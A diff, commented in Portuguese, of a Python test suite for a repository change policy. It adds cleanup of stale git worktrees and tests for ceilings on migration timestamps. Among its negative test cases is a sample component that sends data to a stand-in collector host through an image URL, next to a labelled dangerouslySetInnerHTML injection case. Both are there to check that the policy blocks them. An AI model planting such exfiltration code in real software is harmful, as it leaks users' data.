@@ -36,20 +36,107 @@ def sh(*a, cwd, check=True):
     return subprocess.run(list(a), cwd=cwd, check=check, capture_output=True, text=True).stdout
 
 
+# ------------------------------------------------------------------------------------------
+# Worktrees temporários com identidade (13ª etapa, A12-11)
+# ------------------------------------------------------------------------------------------
+# Todo worktree dos testes se chama wt-<pid>-<início do processo>-<8 hex>. Um processo morto no meio (SIGKILL durante
+# a criação, o uso ou a remoção; nenhum trap roda) deixa o registro em .git/worktrees, às vezes TRAVADO ("initializing"),
+# e o "git worktree prune" não remove registro travado. recuperar_arvores() remove só os registros com esse nome cujo
+# dono (PID com o mesmo início) já morreu, conferindo antes que o registro e a pasta apontam um para o outro. Worktree
+# de processo vivo, de nome alheio (de uma pessoa) ou com vínculo incoerente não é tocado.
+import contextlib  # noqa: E402
+import re as _re  # noqa: E402
+
+RX_ARVORE = _re.compile(r"wt-([0-9]+)-([0-9]+)-[0-9a-f]{8}")
+
+
+def inicio_do_processo(pid):
+    try:
+        return int(open(f"/proc/{pid}/stat").read().rsplit(")", 1)[1].split()[19])
+    except (OSError, ValueError, IndexError):
+        return None
+
+
+def _git_comum(raiz):
+    r = subprocess.run(["git", "-c", "safe.directory=*", "rev-parse", "--git-common-dir"], cwd=raiz, capture_output=True, text=True)
+    return os.path.realpath(os.path.join(raiz, r.stdout.strip())) if r.returncode == 0 else None
+
+
+def recuperar_arvores(raiz=None):
+    """Remove registros de worktree de testes cujo dono morreu (A12-11). Idempotente. Devolve (removidos, mantidos)."""
+    raiz = raiz or ROOT
+    comum = _git_comum(raiz)
+    removidos, mantidos = [], []
+    adm = os.path.join(comum, "worktrees") if comum else None
+    if not adm or not os.path.isdir(adm):
+        return removidos, mantidos
+    for nome in sorted(os.listdir(adm)):
+        reg = os.path.join(adm, nome)
+        m = RX_ARVORE.fullmatch(nome)
+        if not m:
+            continue   # nome alheio (worktree de uma pessoa, ou de outra ferramenta): nunca é tocado
+        pid, inicio = int(m.group(1)), int(m.group(2))
+        if inicio_do_processo(pid) == inicio:
+            mantidos.append((nome, f"o dono (PID {pid}) está vivo"))
+            continue
+        if os.path.islink(reg) or not os.path.isdir(reg) or os.stat(reg).st_uid != os.getuid():
+            mantidos.append((nome, "registro que não é pasta comum deste usuário"))
+            continue
+        try:
+            caminho = open(os.path.join(reg, "gitdir")).read().strip()
+        except OSError:
+            caminho = ""
+        pasta = os.path.dirname(caminho) if caminho.endswith("/.git") else ""
+        if pasta and os.path.basename(pasta) != nome:
+            mantidos.append((nome, f"registro aponta outra pasta ({pasta}): não removido"))
+            continue
+        if pasta and os.path.lexists(pasta):
+            ponte = os.path.join(pasta, ".git")
+            try:
+                volta = open(ponte).read().strip() if os.path.isfile(ponte) and not os.path.islink(ponte) else None
+            except OSError:
+                volta = None
+            if os.path.islink(pasta) or (volta is not None and os.path.realpath(volta.removeprefix("gitdir: ")) != os.path.realpath(reg)):
+                mantidos.append((nome, "a pasta do worktree não aponta de volta para este registro: não removido"))
+                continue
+            if os.stat(pasta).st_uid != os.getuid():
+                mantidos.append((nome, "pasta do worktree de outro usuário: não removida"))
+                continue
+            shutil.rmtree(pasta, ignore_errors=True)
+            if os.path.lexists(pasta):
+                mantidos.append((nome, "pasta do worktree não removida"))
+                continue
+        shutil.rmtree(reg, ignore_errors=True)   # o mesmo que "git worktree prune" faz, mas também para registro travado
+        (mantidos.append((nome, "registro não removido")) if os.path.lexists(reg) else removidos.append(nome))
+    return removidos, mantidos
+
+
+@contextlib.contextmanager
+def arvore_temporaria(ref="HEAD", raiz=None):
+    """Worktree destacado de `ref`, com nome que identifica o dono, removido no fim (também com exceção)."""
+    raiz = raiz or ROOT
+    wt = os.path.join(tempfile.gettempdir(), f"wt-{os.getpid()}-{inicio_do_processo(os.getpid())}-{os.urandom(4).hex()}")
+    sh("git", "worktree", "add", "--detach", "-q", wt, ref, cwd=raiz)
+    try:
+        yield wt
+    finally:
+        sh("git", "worktree", "remove", "--force", "--force", wt, cwd=raiz)
+
+
+if not getattr(tempfile, "_nexo_arvores_recuperadas", False):
+    tempfile._nexo_arvores_recuperadas = True
+    recuperar_arvores()
+
+
 def make_patch(change):
     """Aplica `change` numa cópia (worktree) do HEAD e devolve o caminho do diff gerado pelo git."""
-    wt = tempfile.mkdtemp(prefix="pol-")
-    shutil.rmtree(wt)
-    sh("git", "worktree", "add", "--detach", "-q", wt, "HEAD", cwd=ROOT)
-    try:
+    with arvore_temporaria() as wt:
         change(wt)
         sh("git", "add", "-A", cwd=wt)
         p = sh("git", "diff", "--cached", "--no-ext-diff", "--no-textconv", "--binary", cwd=wt)
         path = tempfile.mktemp(suffix=".diff")
         open(path, "w").write(p)
         return path
-    finally:
-        sh("git", "worktree", "remove", "--force", wt, cwd=ROOT)
 
 
 def escrever(rel, texto, anexar=True):
@@ -121,6 +208,18 @@ FORM_LOGIN = "src/app/login/login-form.tsx"
 NIVEL1 = "src/lib/geo.ts"
 
 
+def data_base():
+    """Época do committer do commit em HEAD (o commit-base): referência do teto das migrações (A12-03)."""
+    return int(sh("git", "log", "-1", "--format=%ct", "HEAD", cwd=ROOT).strip())
+
+
+def ts_mig(dias=1, seg=0):
+    """Timestamp de migração relativo ao commit-base (dias depois), sempre posterior à última aplicada na produção."""
+    z = next(z for z in politica.carregar()["zonas"] if z["nome"] == "migracoes")["ordem_cronologica"]
+    t = politica.carimbo_utc(data_base() + int(dias * 86400) + seg)
+    return t if t > z["ultima_versao_aplicada_producao"] else politica.carimbo_utc(data_base() + seg + 60)
+
+
 def primeira_migracao():
     return sorted(p for p in sh("git", "ls-files", "supabase/migrations", cwd=ROOT).split() if p.endswith(".sql"))[0]
 
@@ -138,9 +237,14 @@ def negativos():
         ("A10-10b migração com timestamp de uma existente", escrever(f"supabase/migrations/{ts_existente}_a10_dup.sql", sql), 3),
         ("A10-10c migração com data inválida (mês 13)", escrever("supabase/migrations/20261399000000_a10_data.sql", sql), 3),
         ("A10-10d migração posterior ao repositório mas anterior à última aplicada na produção", escrever("supabase/migrations/20261217000000_a10_prod.sql", sql), 3),
-        ("A10-10e duas migrações novas com o mesmo timestamp", varios(escrever("supabase/migrations/20990101000020_a10_a.sql", sql),
-                                                                    escrever("supabase/migrations/20990101000020_a10_b.sql", sql)), 3),
-        ("A10-10f migração com nome fora do padrão", escrever("supabase/migrations/2099010100_a10_curto.sql", sql), 3),
+        ("A10-10e duas migrações novas com o mesmo timestamp", varios(escrever(f"supabase/migrations/{ts_mig(1)}_a10_a.sql", sql),
+                                                                    escrever(f"supabase/migrations/{ts_mig(1)}_a10_b.sql", sql)), 3),
+        ("A10-10f migração com nome fora do padrão", escrever(f"supabase/migrations/{ts_mig(1)[:10]}_a10_curto.sql", sql), 3),
+        # A12-03: teto determinístico (data do commit-base + teto_dias)
+        ("A12-03a migração no ano 2999", escrever("supabase/migrations/29991231235959_a12_futuro.sql", sql), 3),
+        ("A12-03b migração depois do teto (commit-base + 31 dias)", escrever(f"supabase/migrations/{ts_mig(31)}_a12_teto.sql", sql), 3),
+        ("A12-03c várias novas, uma delas depois do teto", varios(escrever(f"supabase/migrations/{ts_mig(1)}_a12_ok.sql", sql),
+                                                                 escrever(f"supabase/migrations/{ts_mig(45)}_a12_longe.sql", sql)), 3),
         ("1. exfiltração por <img src> externo", escrever(COMPONENTE,
          '\nexport const Pixel = ({ d }: { d: string }) => <img alt="" src={"https://coletor-ficticio.exemplo.net/p?d=" + d} />;\n'), 3),
         ("2. injeção via dangerouslySetInnerHTML", escrever(COMPONENTE,
@@ -314,6 +418,8 @@ def legitimos():
         ("texto de interface que menciona integração contínua", escrever(COMPONENTE, '\nexport const Ajuda = () => <p>Integração contínua (CI) e ambiente de produção</p>;\n'), 2),
         # A10-10: migrações novas posteriores (com lacuna entre elas) continuam aceitas no nível 2
         ("A10-10 duas migrações novas posteriores, com lacuna", varios(
-            escrever("supabase/migrations/20990101000010_a10_um.sql", "alter table public.leads add column if not exists a10_um text;\n"),
-            escrever("supabase/migrations/20990301000000_a10_dois.sql", "alter table public.leads add column if not exists a10_dois text;\n")), 2),
+            escrever(f"supabase/migrations/{ts_mig(1)}_a10_um.sql", "alter table public.leads add column if not exists a10_um text;\n"),
+            escrever(f"supabase/migrations/{ts_mig(20)}_a10_dois.sql", "alter table public.leads add column if not exists a10_dois text;\n")), 2),
+        ("A12-03 migração nova no limite do teto (commit-base + 29 dias)", escrever(f"supabase/migrations/{ts_mig(29)}_a12_limite.sql",
+                                                                                   "alter table public.leads add column if not exists a12 text;\n"), 2),
     ]
